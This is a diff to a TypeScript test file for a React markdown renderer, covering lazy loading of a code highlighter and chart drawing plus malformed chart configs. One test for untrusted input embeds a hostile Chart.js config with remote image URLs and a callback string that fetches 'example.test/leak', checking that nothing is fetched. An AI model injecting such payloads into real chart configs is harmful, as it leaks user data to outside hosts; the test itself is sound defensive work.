@@ -15,9 +15,53 @@ import { test } from 'node:test';
 import { renderToStaticMarkup } from 'react-dom/server';
 
 import { stripFunctionStrings } from './ChartRenderer';
+import { lazyWithPlain } from './lazyWithPlain';
 import { MarkdownRenderer, readmeImageAllowed } from './MarkdownRenderer';
 
+/** The markup once the parts loaded on demand (the highlighter, the chart drawing) are in. */
+async function loadedMarkup(element: JSX.Element): Promise<string> {
+	// The first render asks for them
+	renderToStaticMarkup(element);
+	await Promise.all([import('./CodeHighlighter'), import('./ChartCanvas')]);
+	await new Promise((resolve) => setImmediate(resolve));
+	return renderToStaticMarkup(element);
+}
+
 const README_URL = '/pipelines/acme.docBrain/v3/README.md';
+
+test('code and charts show as plain text until their libraries load, then drawn', async () => {
+	const content = ['```js', 'const a = 1;', '```', '', '```chartjs', '{"type":"bar","data":{"labels":["a"],"datasets":[]}}', '```'].join('\n');
+	const element = <MarkdownRenderer content={content} />;
+
+	// First render of the process: nothing on demand is loaded yet
+	const before = renderToStaticMarkup(element);
+	assert.match(before, /<code[^>]*>const a = 1;<\/code>/);
+	assert.match(before, /<pre[^>]*>\{&quot;type&quot;:&quot;bar&quot;/);
+	assert.doesNotMatch(before, /<canvas\b|class="token"/);
+
+	const after = await loadedMarkup(element);
+	assert.match(after, /class="token"/);
+	assert.match(after, /<canvas\b/);
+});
+
+test('a library that failed to load is asked for again by the next mount', async () => {
+	let online = false;
+	const Part = lazyWithPlain<object>(async () => {
+		if (!online) throw new Error('offline');
+		return { default: () => <b>drawn</b> };
+	}, () => <i>plain</i>);
+	const mount = async () => {
+		const markup = renderToStaticMarkup(<Part />);
+		await new Promise((resolve) => setImmediate(resolve));
+		return markup;
+	};
+
+	await mount();
+	online = true;
+	// This mount shows the plain version while it asks again
+	assert.match(await mount(), /<i>plain<\/i>/);
+	assert.match(await mount(), /<b>drawn<\/b>/);
+});
 
 test('a relative link resolves against the base URL and is followed', () => {
 	const markup = renderToStaticMarkup(<MarkdownRenderer content="[docs](docs/guide.md)" baseUrl={README_URL} />);
@@ -98,14 +142,14 @@ test('untrusted: raw HTML shows as text', () => {
 	assert.match(html, /&lt;b&gt;bold&lt;\/b&gt;/);
 });
 
-test('untrusted: a chart config holding an image URL or a function string fetches nothing', () => {
+test('untrusted: a chart config holding an image URL or a function string fetches nothing', async () => {
 	// A URL where Chart.js takes a point style, a CSS url() in a color, and a function string in a callback
 	const hostile = {
 		type: 'line',
 		data: { labels: ['a'], datasets: [{ label: 'n', data: [1], pointStyle: 'http://example.test/p.png', backgroundColor: 'url(http://example.test/bg.png)' }] },
 		options: { plugins: { tooltip: { callbacks: { label: "function () { fetch('http://example.test/leak') }" } } } },
 	};
-	const html = renderToStaticMarkup(<MarkdownRenderer untrusted content={['```chartjs', JSON.stringify(hostile), '```'].join('\n')} />);
+	const html = await loadedMarkup(<MarkdownRenderer untrusted content={['```chartjs', JSON.stringify(hostile), '```'].join('\n')} />);
 	assert.match(html, /<canvas\b/i);
 	assert.doesNotMatch(html, FETCHING_ATTR);
 	assert.doesNotMatch(html, /example\.test/);
@@ -246,6 +290,16 @@ test('inline code is styled as a span; a fenced or indented block with no langua
 	// A block with a language draws its own box, with no <pre> around it
 	const highlighted = renderToStaticMarkup(<MarkdownRenderer content={'```js\nconst a = 1;\n```'} />);
 	assert.doesNotMatch(highlighted, /<pre\b/);
+});
+
+test('a chart with no list of datasets, or an unknown type, shows as an error or a bar chart and never throws', () => {
+	const chart = (config: string) => renderToStaticMarkup(<MarkdownRenderer content={`\`\`\`chartjs\n${config}\n\`\`\``} />);
+	for (const data of ['{"labels":["a"]}', '{"datasets":null}', '{"datasets":[null]}', '"x"']) assert.match(chart(`{"type":"bar","data":${data}}`), /datasets/);
+	assert.match(chart('{"type":"constructor","data":{"labels":["a"],"datasets":[{"data":[1]}]}}'), /<canvas|<pre/);
+});
+
+test('a fence with nothing in it yet shows no text', () => {
+	assert.doesNotMatch(renderToStaticMarkup(<MarkdownRenderer content={'```js\n```'} />), /undefined/);
 });
 
 test('no renderer leaves the hast node on an element as node="[object Object]"', () => {
